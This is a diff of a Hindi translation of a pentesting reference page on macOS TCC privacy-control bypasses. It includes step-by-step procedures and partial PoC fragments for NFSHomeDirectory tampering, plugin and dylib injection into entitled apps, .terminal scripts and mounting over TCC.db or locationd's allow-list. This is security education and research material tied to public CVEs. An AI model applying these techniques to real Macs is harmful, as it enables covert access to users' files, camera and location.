+### <span class="translation-source-anchor" id="hunting-for-env-var-driven-file-writes"></span>एनवायरनमेंट वेरिएबल से संचालित फ़ाइल लेखन की तलाश
 
-पिछली दो entries एक ही generic technique के उदाहरण हैं, इसलिए इसके और उदाहरण तलाशना उपयोगी है: **TCC-privileged apps में load किए गए frameworks अक्सर debug/logging environment variables देते हैं, जिनसे process caller द्वारा नियंत्रित path पर file बना सकता है**।
+पिछली दो प्रविष्टियाँ एक ही सामान्य तकनीक के उदाहरण हैं, और ऐसी और चीज़ें तलाशना उपयोगी है: **TCC-विशेषाधिकार प्राप्त ऐप्स में लोड होने वाले फ़्रेमवर्क अक्सर डिबग/लॉगिंग एनवायरनमेंट वेरिएबल उपलब्ध कराते हैं, जिनसे प्रक्रिया कॉलर-नियंत्रित पथ पर फ़ाइल बनाती है**।
 
-इन्हें खोजने का तरीका:
+उन्हें खोजने की कार्यविधि:
 
-1. FDA या कोई अन्य महत्वपूर्ण TCC permission (`Music`, `TV`, `Terminal`, MDM agents...) वाले target को चुनें और उससे link होने वाले frameworks की सूची बनाएँ (`otool -L`, `vmmap`)।
-2. उन frameworks में `getenv` strings खोजें: `strings -a /System/Library/Frameworks/<X>.framework/<X> | grep -iE '^[A-Z0-9_]{6,}$'`।
-3. `launchctl setenv NAME /path/you/control` से candidate variables सेट करें, app launch करें और `fs_usage -w -f filesys <pid>` या `sudo fs_usage | grep <path>` से filesystem पर उसकी गतिविधि देखें।
-4. अगर process आपकी directory में कोई file **बनाता या rename करता है**, तो आपके पास write primitive है: destination को symlink पर point करें (या बीच की directory में race condition का फायदा उठाएँ, जैसा ऊपर CVE-2024-44131 में है), ताकि write को `~/Library/Application Support/com.apple.TCC/TCC.db` पर redirect किया जा सके।
-
-> [!TIP]
-> इसकी दो सीमाएँ हैं। पहली, **hardened-runtime binaries के लिए `DYLD_*` variables को अनदेखा किया जाता है**, जब तक कि app में [`com.apple.security.cs.allow-dyld-environment-variables`](https://developer.apple.com/documentation/bundleresources/entitlements/com.apple.security.cs.allow-dyld-environment-variables) entitlement शामिल न हो ("एक Boolean value जो बताती है कि dynamic linker environment variables से app प्रभावित हो सकता है या नहीं; इनका उपयोग app के process में code inject करने के लिए किया जा सकता है") — [Notarization: the hardened runtime](https://eclecticlight.co/2021/01/07/notarization-the-hardened-runtime/) भी देखें। दूसरी, Apple framework की debug variables की report मिलने पर उन्हें एक-एक करके हटा देता है, इसलिए macOS के किसी एक release पर काम करने वाला variable अक्सर अगले release में हट चुका होता है। अगर variable सेट करने के बाद app बिना कोई संदेश दिए launch होने से मना कर दे, तो उस variable को पहले से filtered मानें।<sup>[[7]](#references)[[8]](#references)</sup>
-
-Linker variables से इसी तरह की तरकीब के लिए [macOS Dyld Hijacking & DYLD_INSERT_LIBRARIES](../../../macos-proces-abuse/macos-library-injection/macos-dyld-hijacking-and-dyld_insert_libraries.md) देखें।
-
-### Apple Remote Desktop
-
-Root के रूप में आप इस service को enable कर सकते थे और **ARD agent को full disk access मिलता**, जिसका उपयोग कोई user उससे नया **TCC user database** copy करवाने के लिए कर सकता था।
-
-## **NFSHomeDirectory** के ज़रिए
-
-TCC, user-विशिष्ट resources तक पहुँच को नियंत्रित करने के लिए user के HOME folder में database का उपयोग करता है: **$HOME/Library/Application Support/com.apple.TCC/TCC.db**।\
-इसलिए, अगर user TCC को ऐसे $HOME env variable के साथ restart करवा सके जो **किसी दूसरे folder** की ओर point करता हो, तो user **/Library/Application Support/com.apple.TCC/TCC.db** में नया TCC database बना सकता है और TCC को किसी भी app को कोई भी TCC permission देने के लिए धोखा दे सकता है।
+1. FDA या कोई अन्य आकर्षक TCC अनुमति वाला लक्ष्य चुनें (`Music`, `TV`, `Terminal`, MDM एजेंट...) और उन फ़्रेमवर्क की सूची बनाएँ जिनसे वह लिंक होता है (`otool -L`, `vmmap`)।
+2. उन फ़्रेमवर्क में `getenv` स्ट्रिंग खोजें: `strings -a /System/Library/Frameworks/<X>.framework/<X> | grep -iE '^[A-Z0-9_]{6,}$'`।
+3. `launchctl setenv NAME /path/you/control` के ज़रिए संभावित वेरिएबल सेट करें, ऐप लॉन्च करें और देखें कि वह फ़ाइल सिस्टम पर क्या करता है—`fs_usage -w -f filesys <pid>` या `sudo fs_usage | grep <path>` से।
+4. अगर प्रक्रिया आपकी डायरेक्टरी में कोई फ़ाइल **बनाती या उसका नाम बदलती है** , तो आपके पास फ़ाइल लिखने की एक क्षमता है: गंतव्य को सिमलिंक पर सेट करें (या बीच की डायरेक्टरी में रेस करें, जैसा ऊपर CVE-2024-44131 में है), ताकि लेखन `~/Library/Application Support/com.apple.TCC/TCC.db` पर पुनर्निर्देशित हो जाए।
 
 > [!TIP]
-> ध्यान दें कि Apple **`$HOME` का value** user के profile में मौजूद **`NFSHomeDirectory`** attribute की setting से लेता है। इसलिए, अगर आप किसी ऐसे application को compromise करते हैं जिसे इस value को modify करने की permission है (**`kTCCServiceSystemPolicySysAdminFiles`**), तो आप TCC bypass के लिए इस विकल्प को **weaponize** कर सकते हैं।
+> इस पर दो सीमाएँ हैं। पहली, **हार्डन्ड-रनटाइम बाइनरी में `DYLD_*` वेरिएबल अनदेखे किए जाते हैं** , जब तक ऐप में [`com.apple.security.cs.allow-dyld-environment-variables`](https://developer.apple.com/documentation/bundleresources/entitlements/com.apple.security.cs.allow-dyld-environment-variables) एंटाइटलमेंट न हो ("एक बूलियन मान जो बताता है कि क्या ऐप डायनेमिक लिंकर एनवायरनमेंट वेरिएबल से प्रभावित हो सकता है, जिनका उपयोग आप ऐप की प्रक्रिया में कोड इंजेक्ट करने के लिए कर सकते हैं") — यह भी देखें: [नोटराइज़ेशन: हार्डन्ड रनटाइम](https://eclecticlight.co/2021/01/07/notarization-the-hardened-runtime/)। दूसरी, Apple रिपोर्ट किए जाने पर फ़्रेमवर्क के अलग-अलग डिबग वेरिएबल हटा देता है, इसलिए किसी macOS रिलीज़ में काम करने वाला वेरिएबल अक्सर अगली रिलीज़ में नहीं रहता। अगर कोई ऐप वेरिएबल सेट करने के बाद चुपचाप लॉन्च होने से इनकार कर दे, तो मान लें कि उस वेरिएबल को पहले ही फ़िल्टर कर दिया गया है।<sup>[[7]](#references)[[8]](#references)</sup>
+
+लिंकर वेरिएबल्स के साथ इसी तरह की तरकीब के लिए [macOS Dyld Hijacking & DYLD_INSERT_LIBRARIES](../../../macos-proces-abuse/macos-library-injection/macos-dyld-hijacking-and-dyld_insert_libraries.md) देखें।
+
+### <span class="translation-source-anchor" id="apple-remote-desktop"></span>Apple रिमोट डेस्कटॉप
+
+रूट के रूप में आप इस सेवा को सक्षम कर सकते थे और **ARD एजेंट को पूरी डिस्क तक पहुँच मिलेगी** , जिसका उपयोग कोई उपयोगकर्ता नई **TCC उपयोगकर्ता डेटाबेस** की प्रतिलिपि बनवाने के लिए कर सकता था।
+
+## <span class="translation-source-anchor" id="by-nfshomedirectory"></span>**NFSHomeDirectory** के माध्यम से
+
+TCC उपयोगकर्ता-विशिष्ट संसाधनों तक पहुँच नियंत्रित करने के लिए उपयोगकर्ता के HOME फ़ोल्डर में **$HOME/Library/Application Support/com.apple.TCC/TCC.db** पर डेटाबेस का उपयोग करता है।\
+इसलिए, यदि उपयोगकर्ता $HOME env वेरिएबल को **किसी दूसरे फ़ोल्डर** की ओर इंगित करके TCC को पुनः आरंभ करने में सफल हो जाता है, तो वह **/Library/Application Support/com.apple.TCC/TCC.db** में नया TCC डेटाबेस बना सकता है और TCC को किसी भी ऐप को कोई भी TCC अनुमति देने के लिए धोखा दे सकता है।
+
+> [!TIP]
+> ध्यान दें कि Apple उपयोगकर्ता की प्रोफ़ाइल में **`NFSHomeDirectory`** एट्रिब्यूट में संग्रहीत सेटिंग का उपयोग **`$HOME` के मान** के लिए करता है। इसलिए, यदि आप इस मान को संशोधित करने की अनुमति वाले किसी ऐप (**`kTCCServiceSystemPolicySysAdminFiles`**) से समझौता कर लेते हैं, तो आप TCC बायपास के साथ इस विकल्प का **दुरुपयोग कर सकते हैं**।
 
 ### [CVE-2020–9934 - TCC](#c19b) <a href="#c19b" id="c19b"></a>
 
-### [CVE-2020-27937 - Directory Utility](#cve-2020-27937-directory-utility-1)
+### <span class="translation-source-anchor" id="cve-2020-27937---directory-utility"></span>[CVE-2020-27937 - निर्देशिका उपयोगिता](#cve-2020-27937-directory-utility-1)
 
 ### CVE-2021-30970 - Powerdir
 
-**पहले POC** में user के **HOME** folder को modify करने के लिए [**dsexport**](https://www.unix.com/man-page/osx/1/dsexport/) और [**dsimport**](https://www.unix.com/man-page/osx/1/dsimport/) का उपयोग किया गया है।
+**पहला POC** [**dsexport**](https://www.unix.com/man-page/osx/1/dsexport/) का उपयोग करता है और और [**dsimport**](https://www.unix.com/man-page/osx/1/dsimport/) का उपयोग उपयोगकर्ता के **HOME** फ़ोल्डर को संशोधित करने के लिए करता है।
 
-1. Target app के लिए _csreq_ blob प्राप्त करें।
-2. ज़रूरी access और _csreq_ blob वाली fake _TCC.db_ file रखें।
-3. [**dsexport**](https://www.unix.com/man-page/osx/1/dsexport/) से user की Directory Services entry export करें।
-4. User की home directory बदलने के लिए Directory Services entry modify करें।
-5. Modified Directory Services entry को [**dsimport**](https://www.unix.com/man-page/osx/1/dsimport/) से import करें।
-6. User का _tccd_ रोकें और process reboot करें।
+1. लक्ष्य ऐप के लिए _csreq_ ब्लॉब प्राप्त करें।
+2. आवश्यक पहुँच और _csreq_ ब्लॉब वाली एक नकली _TCC.db_ फ़ाइल रखें।
+3. [**dsexport**](https://www.unix.com/man-page/osx/1/dsexport/) के साथ उपयोगकर्ता की Directory Services प्रविष्टि निर्यात करें।
+4. उपयोगकर्ता की होम डायरेक्टरी बदलने के लिए Directory Services प्रविष्टि संशोधित करें।
+5. संशोधित Directory Services प्रविष्टि को [**dsimport**](https://www.unix.com/man-page/osx/1/dsimport/) के साथ आयात करें।
+6. उपयोगकर्ता का _tccd_ रोकें और प्रक्रिया को रीबूट करें।
 
-दूसरे POC में **`/usr/libexec/configd`** का उपयोग किया गया, जिसके पास `com.apple.private.tcc.allow` entitlement था और उसका value `kTCCServiceSystemPolicySysAdminFiles` था।\
-**`-t`** option के साथ **`configd`** चलाना संभव था, जिससे attacker **load करने के लिए custom Bundle निर्दिष्ट कर सकता था**। इसलिए, exploit में user की home directory बदलने के लिए **`dsexport`** और **`dsimport`** के तरीके को **`configd` code injection** से **बदल दिया गया**।
+दूसरे POC में **`/usr/libexec/configd`** का उपयोग किया गया था, जिसमें `com.apple.private.tcc.allow` को `kTCCServiceSystemPolicySysAdminFiles` मान दिया गया था।\
+**`configd`** को **`-t`** विकल्प के साथ चलाना संभव था; हमलावर **लोड करने के लिए एक कस्टम Bundle** निर्दिष्ट कर सकता था। इसलिए, यह एक्सप्लॉइट उपयोगकर्ता की होम डायरेक्टरी बदलने के **`dsexport`** और **`dsimport`** तरीके को **बदल देता है**— और उसकी जगह **`configd` कोड इंजेक्शन** का उपयोग करता है।
 
-अधिक जानकारी के लिए [**original report**](https://www.microsoft.com/en-us/security/blog/2022/01/10/new-macos-vulnerability-powerdir-could-lead-to-unauthorized-user-data-access/) देखें।<sup>[[11]](#references)</sup>
+अधिक जानकारी के लिए [**मूल रिपोर्ट**](https://www.microsoft.com/en-us/security/blog/2022/01/10/new-macos-vulnerability-powerdir-could-lead-to-unauthorized-user-data-access/) देखें।<sup>[[11]](#references)</sup>
 
-## process injection के ज़रिए
+## <span class="translation-source-anchor" id="by-process-injection"></span>प्रोसेस इंजेक्शन द्वारा
 
-किसी process में code inject करने और उसके TCC privileges का दुरुपयोग करने की अलग-अलग techniques हैं:
+किसी प्रोसेस के अंदर कोड इंजेक्ट करने और उसके TCC विशेषाधिकारों का दुरुपयोग करने की अलग-अलग तकनीकें हैं:
 
 
 {{#ref}}
 ../../../macos-proces-abuse/
 {{#endref}}
 
-इसके अलावा, TCC bypass करने के लिए मिलने वाला सबसे आम process injection **plugins (load library)** के ज़रिए होता है।\
-Plugins अतिरिक्त code होते हैं, जो आमतौर पर libraries या plist के रूप में होते हैं। इन्हें **main application load करता है** और ये उसी के context में execute होते हैं। इसलिए, अगर main application को TCC-restricted files तक access था (granted permissions या entitlements के ज़रिए), तो **custom code को भी वह access मिलेगा**।
+इसके अलावा, TCC को बायपास करने के लिए सबसे आम तौर पर इस्तेमाल किया जाने वाला प्रोसेस इंजेक्शन **प्लग-इन (लोड लाइब्रेरी)** के ज़रिए होता है।\
+प्लग-इन अतिरिक्त कोड होते हैं, जो आम तौर पर लाइब्रेरी या plist के रूप में होते हैं। इन्हें **मुख्य ऐप्लिकेशन लोड करता है** और ये उसी के संदर्भ में चलते हैं। इसलिए, यदि मुख्य ऐप्लिकेशन को TCC द्वारा प्रतिबंधित फ़ाइलों तक पहुँच मिली हुई थी (दी गई अनुमतियों या entitlements के ज़रिए), तो **कस्टम कोड को भी यह पहुँच मिल जाएगी**।
 
-### CVE-2020-27937 - Directory Utility
+### <span class="translation-source-anchor" id="cve-2020-27937---directory-utility-1"></span>CVE-2020-27937 - डायरेक्टरी यूटिलिटी
 
-Application `/System/Library/CoreServices/Applications/Directory Utility.app` के पास **`kTCCServiceSystemPolicySysAdminFiles`** entitlement था, यह **`.daplug`** extension वाले plugins load करता था और इसमें **hardened** runtime नहीं था।
+ऐप्लिकेशन `/System/Library/CoreServices/Applications/Directory Utility.app` के पास **`kTCCServiceSystemPolicySysAdminFiles`** entitlement था, यह **`.daplug`** एक्सटेंशन वाले प्लग-इन लोड करता था और इसमें **hardened runtime सक्षम नहीं था**।
 
-इस CVE को weaponize करने के लिए **`NFSHomeDirectory`** को (पिछले entitlement का दुरुपयोग करके) **बदला जाता है**, ताकि user का TCC database **कब्ज़े में लेकर** TCC bypass किया जा सके।
+इस CVE का हथियार के रूप में इस्तेमाल करने के लिए, **`NFSHomeDirectory`** को (पिछले entitlement का दुरुपयोग करके) **बदला** जाता है, ताकि **उपयोगकर्ता के TCC डेटाबेस पर नियंत्रण किया जा सके** और TCC को बायपास किया जा सके।
 
-अधिक जानकारी के लिए [**original report**](https://wojciechregula.blog/post/change-home-directory-and-bypass-tcc-aka-cve-2020-27937/) देखें।<sup>[[12]](#references)</sup>
+अधिक जानकारी के लिए [**मूल रिपोर्ट देखें**](https://wojciechregula.blog/post/change-home-directory-and-bypass-tcc-aka-cve-2020-27937/)।<sup>[[12]](#references)</sup>
 
 ### CVE-2020-29621 - Coreaudiod
 
-Binary **`/usr/sbin/coreaudiod`** के पास `com.apple.security.cs.disable-library-validation` और `com.apple.private.tcc.manager` entitlements थे। पहला **code injection की अनुमति देता था** और दूसरा उसे **TCC manage करने का access देता था**।
+बाइनरी **`/usr/sbin/coreaudiod`** के पास `com.apple.security.cs.disable-library-validation` और `com.apple.private.tcc.manager` entitlements थे। पहले entitlement से **कोड इंजेक्शन की अनुमति मिलती थी** और दूसरे से उसे **TCC प्रबंधित करने** की पहुँच मिलती थी।
 
-यह binary `/Library/Audio/Plug-Ins/HAL` folder से **third-party plug-ins** load कर सकता था। इसलिए, इस PoC से **plugin load करके TCC permissions का दुरुपयोग करना** संभव था:<sup>[[13]](#references)</sup>
+इस बाइनरी को `/Library/Audio/Plug-Ins/HAL` फ़ोल्डर से **तृतीय-पक्ष प्लग-इन** लोड करने की अनुमति थी। इसलिए, इस PoC से **प्लग-इन लोड करना और TCC अनुमतियों का दुरुपयोग करना** संभव था:<sup>[[13]](#references)</sup>
 
 ```objectivec
 #import <Foundation/Foundation.h>
@@ -324,19 +324,19 @@ __attribute__((constructor)) static void constructor(int argc, const char **argv
     exit(0);
 ```
 
-अधिक जानकारी के लिए [**मूल रिपोर्ट**](https://wojciechregula.blog/post/play-the-music-and-bypass-tcc-aka-cve-2020-29621/) देखें।<sup>[[13]](#references)</sup>
+अधिक जानकारी के लिए [**मूल रिपोर्ट देखें**](https://wojciechregula.blog/post/play-the-music-and-bypass-tcc-aka-cve-2020-29621/)।<sup>[[13]](#references)</sup>
 
-### Device Abstraction Layer (DAL) Plug-Ins
+### <span class="translation-source-anchor" id="device-abstraction-layer-dal-plug-ins"></span>डिवाइस एब्स्ट्रैक्शन लेयर (DAL) प्लग-इन
 
-वे System applications जो Core Media I/O के ज़रिए camera stream खोलते हैं (ऐसे apps जिनमें **`kTCCServiceCamera`** होता है), `/Library/CoreMediaIO/Plug-Ins/DAL` में मौजूद इन plugins को **अपने process में load करते हैं** (यह SIP restricted नहीं है)।
+Core Media I/O के ज़रिए कैमरा स्ट्रीम खोलने वाले सिस्टम ऐप्लिकेशन (**`kTCCServiceCamera`** वाले ऐप्स) `/Library/CoreMediaIO/Plug-Ins/DAL` में मौजूद इन प्लग-इन को **प्रोसेस के अंदर लोड करते हैं** (यह SIP द्वारा प्रतिबंधित नहीं है)।
 
-वहाँ केवल common **constructor** वाली library रखने से **code inject** हो जाएगा।
+वहाँ आम **कंस्ट्रक्टर** वाली लाइब्रेरी रखने भर से **कोड इंजेक्ट** हो जाएगा।
 
-Apple के कई applications इस vulnerability से प्रभावित थे।
+Apple के कई ऐप्लिकेशन इस तरह असुरक्षित थे।
 
-### Firefox
+### <span class="translation-source-anchor" id="firefox"></span>फ़ायरफ़ॉक्स
 
-Firefox application में `com.apple.security.cs.disable-library-validation` और `com.apple.security.cs.allow-dyld-environment-variables` entitlements थे:<sup>[[14]](#references)</sup>
+Firefox ऐप्लिकेशन के पास `com.apple.security.cs.disable-library-validation` और `com.apple.security.cs.allow-dyld-environment-variables` entitlements थे:<sup>[[14]](#references)</sup>
 
 ```xml
 codesign -d --entitlements :- /Applications/Firefox.app
@@ -364,17 +364,17 @@ Executable=/Applications/Firefox.app/Contents/MacOS/firefox
 </plist>
 ```
 
-इसका आसानी से शोषण कैसे करें, इसकी अधिक जानकारी के लिए [**मूल रिपोर्ट देखें**](https://wojciechregula.blog/post/how-to-rob-a-firefox/).<sup>[[14]](#references)</sup>
+इसे आसानी से कैसे exploit करें, इसकी अधिक जानकारी के लिए [**मूल रिपोर्ट देखें**](https://wojciechregula.blog/post/how-to-rob-a-firefox/)।<sup>[[14]](#references)</sup>
 
 ### CVE-2020-10006
 
-बाइनरी `/system/Library/Filesystems/acfs.fs/Contents/bin/xsanctl` के पास **`com.apple.private.tcc.allow`** और **`com.apple.security.get-task-allow`** entitlements थे, जिनकी मदद से process के अंदर code inject करना और TCC privileges का उपयोग करना संभव था।
+बाइनरी `/system/Library/Filesystems/acfs.fs/Contents/bin/xsanctl` के पास **`com.apple.private.tcc.allow`** और **`com.apple.security.get-task-allow`** entitlements थे, जिनकी मदद से प्रोसेस के अंदर कोड इंजेक्ट करके TCC विशेषाधिकारों का इस्तेमाल किया जा सकता था।
 
 ### CVE-2023-26818 - Telegram
 
-Telegram के पास **`com.apple.security.cs.allow-dyld-environment-variables`** और **`com.apple.security.cs.disable-library-validation`** entitlements थे, इसलिए उनका दुरुपयोग करके इसके permissions तक पहुंचना संभव था, जैसे camera से recording करना। आप [**writeup में payload देख सकते हैं**](https://danrevah.github.io/2023/05/15/CVE-2023-26818-Bypass-TCC-with-Telegram/).<sup>[[15]](#references)</sup>
+Telegram के पास **`com.apple.security.cs.allow-dyld-environment-variables`** और **`com.apple.security.cs.disable-library-validation`** एंटाइटलमेंट थे, इसलिए इसका दुरुपयोग करके **इसकी अनुमतियों तक पहुँच** पाना संभव था, जैसे कैमरे से रिकॉर्डिंग करना। आप [**राइटअप में पेलोड ढूँढ़ सकते हैं**](https://danrevah.github.io/2023/05/15/CVE-2023-26818-Bypass-TCC-with-Telegram/)।<sup>[[15]](#references)</sup>
 
-ध्यान दें कि library load करने के लिए env variable का उपयोग करने हेतु, इस library को inject करने के लिए एक **custom plist** बनाई गई थी और उसे launch करने के लिए **`launchctl`** का उपयोग किया गया था:<sup>[[15]](#references)</sup>
+ध्यान दें कि लाइब्रेरी लोड करने के लिए एनवायरनमेंट वैरिएबल का उपयोग कैसे किया जाता है। इस लाइब्रेरी को इंजेक्ट करने के लिए एक **कस्टम plist** बनाई गई और इसे लॉन्च करने के लिए **`launchctl`** का उपयोग किया गया:<sup>[[15]](#references)</sup>
 
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
@@ -406,15 +406,15 @@ Telegram के पास **`com.apple.security.cs.allow-dyld-environment-variab
 launchctl load com.telegram.launcher.plist
 ```
 
-## open invocations के ज़रिए
+## <span class="translation-source-anchor" id="by-open-invocations"></span>open इनवोकेशन के ज़रिए
 
-Sandboxed होने पर भी **`open`** को invoke करना संभव है।
+सैंडबॉक्स में रहते हुए भी **`open`** को इनवोक करना संभव है
 
-### Terminal Scripts
+### <span class="translation-source-anchor" id="terminal-scripts"></span>टर्मिनल स्क्रिप्ट
 
-Terminal को **Full Disk Access (FDA)** देना काफी आम है, कम-से-कम उन कंप्यूटरों पर जिनका इस्तेमाल तकनीकी लोग करते हैं। इसके साथ **`.terminal`** scripts को invoke करना भी संभव है।
+टर्मिनल को **पूर्ण डिस्क एक्सेस (FDA)** देना काफ़ी आम है, कम-से-कम तकनीकी लोगों द्वारा इस्तेमाल किए जाने वाले कंप्यूटरों में। इसके ज़रिए **`.terminal`** स्क्रिप्ट को इनवोक करना भी संभव है।
 
-**`.terminal`** scripts plist files होती हैं, जैसे यह फ़ाइल, जिसमें execute करने के लिए command **`CommandString`** key में होती है:
+**`.terminal`** स्क्रिप्ट plist फ़ाइलें होती हैं, जैसे यह फ़ाइल, जिसमें निष्पादित करने के लिए कमांड **`CommandString`** कुंजी में होती है:
 
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
@@ -434,7 +434,7 @@ Terminal को **Full Disk Access (FDA)** देना काफी आम ह�
 </plist>
 ```
 
-कोई एप्लिकेशन /tmp जैसी जगह पर टर्मिनल स्क्रिप्ट लिख सकता है और उसे किसी ऐसे कमांड से लॉन्च कर सकता है:
+कोई एप्लिकेशन /tmp जैसी जगह पर टर्मिनल स्क्रिप्ट लिख सकता है और इसे इस तरह के कमांड से लॉन्च कर सकता है:
 
 ```objectivec
 // Write plist in /tmp/tcc.terminal
@@ -447,12 +447,12 @@ exploit_location]; task.standardOutput = pipe;
 [task launch];
 ```
 
-## माउंट करके
+## <span class="translation-source-anchor" id="by-mounting"></span>माउंट करके
 
-### CVE-2020-9771 - mount_apfs TCC बायपास और प्रिविलेज एस्केलेशन
+### <span class="translation-source-anchor" id="cve-2020-9771---mount_apfs-tcc-bypass-and-privilege-escalation"></span>CVE-2020-9771 - mount_apfs TCC बायपास और विशेषाधिकार वृद्धि
 
-**कोई भी यूज़र** (यहाँ तक कि बिना प्रिविलेज वाले यूज़र भी) Time Machine snapshot बना और माउंट कर सकता है, और उस snapshot की **सभी फ़ाइलों तक पहुँच** प्राप्त कर सकता है।\
-इसके लिए आवश्यक **एकमात्र प्रिविलेज** यह है कि इस्तेमाल किए गए एप्लिकेशन (जैसे `Terminal`) को **Full Disk Access** (FDA) (`kTCCServiceSystemPolicyAllfiles`) दिया गया हो, जिसे किसी एडमिन द्वारा प्रदान करना आवश्यक है।<sup>[[2]](#references)</sup>
+**कोई भी उपयोगकर्ता** (यहाँ तक कि बिना विशेषाधिकार वाले उपयोगकर्ता भी) Time Machine स्नैपशॉट बना और माउंट कर सकता है और उस स्नैपशॉट की **सभी फ़ाइलों तक पहुँच** सकता है।\
+इसके लिए **एकमात्र आवश्यक विशेषाधिकार** यह है कि उपयोग किए गए एप्लिकेशन (जैसे `Terminal`) को **पूर्ण डिस्क एक्सेस** (FDA) की अनुमति (`kTCCServiceSystemPolicyAllfiles`) मिली हो, जिसे किसी एडमिन द्वारा देना आवश्यक है।<sup>[[2]](#references)</sup>
 
 ```bash
 # Create snapshot
@@ -474,11 +474,11 @@ mkdir /tmp/snap
 ls /tmp/snap/Users/admin_user # This will work
 ```
 
-एक अधिक विस्तृत व्याख्या [**मूल रिपोर्ट में पाई जा सकती है**](https://theevilbit.github.io/posts/cve_2020_9771/)**.**<sup>[[20]](#references)</sup>
+अधिक विस्तृत व्याख्या [**मूल रिपोर्ट में मिल सकती है**](https://theevilbit.github.io/posts/cve_2020_9771/)**।**<sup>[[20]](#references)</sup>
 
-### CVE-2021-1784 & CVE-2021-30808 - Mount over TCC file
+### <span class="translation-source-anchor" id="cve-2021-1784--cve-2021-30808---mount-over-tcc-file"></span>CVE-2021-1784 और CVE-2021-30808 - TCC फ़ाइल पर माउंट करना
 
-भले ही TCC DB फ़ाइल सुरक्षित हो, फिर भी **डायरेक्टरी पर mount over करके** एक नई TCC.db फ़ाइल लगाना संभव था:
+भले ही TCC DB फ़ाइल सुरक्षित थी, फिर भी एक नई TCC.db फ़ाइल को **डायरेक्टरी पर माउंट करना** संभव था:
 
 ```bash
 # CVE-2021-1784
@@ -501,56 +501,56 @@ def create_dmg():
     os.system("hdiutil detach /tmp/mnt 1>/dev/null")
 ```
 
-[**original writeup**](https://theevilbit.github.io/posts/cve-2021-30808/) में **full exploit** देखें।<sup>[[21]](#references)</sup>
+[**मूल राइटअप**](https://theevilbit.github.io/posts/cve-2021-30808/) में **पूरा एक्सप्लॉइट** देखें।<sup>[[21]](#references)</sup>
 
 ### CVE-2024-40855
 
-जैसा कि [original writeup](https://www.kandji.io/blog/macos-audit-story-part2) में बताया गया है, इस CVE ने `diskarbitrationd` का दुरुपयोग किया।<sup>[[16]](#references)</sup>
+जैसा कि [मूल राइटअप](https://www.kandji.io/blog/macos-audit-story-part2) में बताया गया है, इस CVE में `diskarbitrationd` का दुरुपयोग किया गया।<sup>[[16]](#references)</sup>
 
-सार्वजनिक `DiskArbitration` framework का फ़ंक्शन `DADiskMountWithArgumentsCommon` सुरक्षा जाँच करता था। हालाँकि, `diskarbitrationd` को सीधे कॉल करके इसे bypass करना संभव था, जिससे path में `../` elements और symlinks का इस्तेमाल किया जा सकता था।
+सार्वजनिक `DiskArbitration` फ़्रेमवर्क का `DADiskMountWithArgumentsCommon` फ़ंक्शन सुरक्षा जाँच करता था। हालाँकि, `diskarbitrationd` को सीधे कॉल करके इसे बायपास करना संभव है, और इस तरह पाथ में `../` एलिमेंट और सिमलिंक का उपयोग किया जा सकता है।
 
-इससे attacker किसी भी location पर arbitrary mounts कर सकता था, यहाँ तक कि `diskarbitrationd` के `com.apple.private.security.storage-exempt.heritable` entitlement के कारण TCC database के ऊपर भी mount कर सकता था।
+इससे हमलावर किसी भी स्थान पर मनमाने ढंग से माउंट कर सकता था, यहाँ तक कि TCC डेटाबेस के ऊपर भी, क्योंकि `diskarbitrationd` के पास `com.apple.private.security.storage-exempt.heritable` एंटाइटलमेंट था।
 
-### asr
+### <span class="translation-source-anchor" id="asr"></span>एएसआर
 
-टूल **`/usr/sbin/asr`** पूरे disk को copy करके किसी दूसरी जगह mount करने देता था, जिससे TCC protections bypass हो जाती थीं।
+**`/usr/sbin/asr`** टूल पूरे डिस्क को कॉपी करके किसी दूसरी जगह माउंट करने देता था और इस तरह TCC सुरक्षा को बायपास करता था।
 
-### CVE-2022-22655 - Location Services
+### <span class="translation-source-anchor" id="cve-2022-22655---location-services"></span>CVE-2022-22655 - लोकेशन सेवाएँ
 
-Location Services, अन्य services की तरह TCC database में **नहीं** रखी जातीं। इन्हें `locationd` manage करता है, जो अपनी allow-list **`/var/db/locationd/clients.plist`** में रखता है:<sup>[[4]](#references)</sup>
+लोकेशन सर्विसेज़ अन्य सेवाओं की तरह TCC डेटाबेस में **नहीं** रखी जातीं। इनका प्रबंधन `locationd` करता है, जो अपनी अलग अनुमति-सूची **`/var/db/locationd/clients.plist`** में रखता है:<sup>[[4]](#references)</sup>
 
 ```bash
 # Requires FDA to read
 sudo plutil -p /var/db/locationd/clients.plist | head -40
 ```
 
-Each entry client (bundle ID या executable path) से keyed होती है और इसमें `Authorized`, `BundleId`, `Executable` और `Registered` जैसे fields होते हैं।<sup>[[4]](#references)</sup>
+हर प्रविष्टि क्लाइंट (बंडल ID या एक्ज़ीक्यूटेबल पाथ) के आधार पर होती है और उसमें `Authorized`, `BundleId`, `Executable` और `Registered` जैसे फ़ील्ड होते हैं।<sup>[[4]](#references)</sup>
 
-`clients.plist` फ़ाइल स्वयं Sandbox/TCC द्वारा सुरक्षित है और इसे root के रूप में भी edit नहीं किया जा सकता — लेकिन **`/var/db/locationd/` directory को mount करने से सुरक्षित नहीं किया गया था**। इसलिए root के रूप में चल रहा attacker अपनी `clients.plist` वाली disk image बना सकता था (जिसमें उसका binary `Authorized` marked हो), उसे directory के ऊपर mount कर सकता था और forged allow-list को लागू करने के लिए `locationd` restart कर सकता था।<sup>[[3]](#references)</sup>
+`clients.plist` फ़ाइल स्वयं Sandbox/TCC द्वारा सुरक्षित है और इसे रूट के रूप में भी संपादित नहीं किया जा सकता—लेकिन **`/var/db/locationd/` डायरेक्टरी को माउंट करने से सुरक्षित नहीं किया गया था**। इसलिए, रूट के रूप में चल रहा हमलावर अपनी `clients.plist` (जिसमें उसके बाइनरी को `Authorized` चिह्नित किया गया हो) वाली डिस्क इमेज बना सकता था, उसे डायरेक्टरी पर माउंट कर सकता था, और फिर `locationd` को रीस्टार्ट करके जाली अनुमति-सूची लागू कर सकता था।<sup>[[3]](#references)</sup>
 
 > [!TIP]
-> यह ऊपर बताए गए `hdiutil`/`mount` TCC bypasses जैसा ही pattern है: *file* सुरक्षित है, लेकिन जिस *directory* में वह रखी है, वह नहीं; इसलिए file के बजाय पूरी directory replace कर दें।
+> यह ऊपर बताए गए `hdiutil`/`mount` TCC बाईपास जैसा ही तरीका है: *फ़ाइल* सुरक्षित है, लेकिन वह जिस *डायरेक्टरी में रखी है* वह सुरक्षित नहीं है, इसलिए फ़ाइल के बजाय पूरी डायरेक्टरी को बदल दिया जाता है।
 
-## Startup apps के जरिए
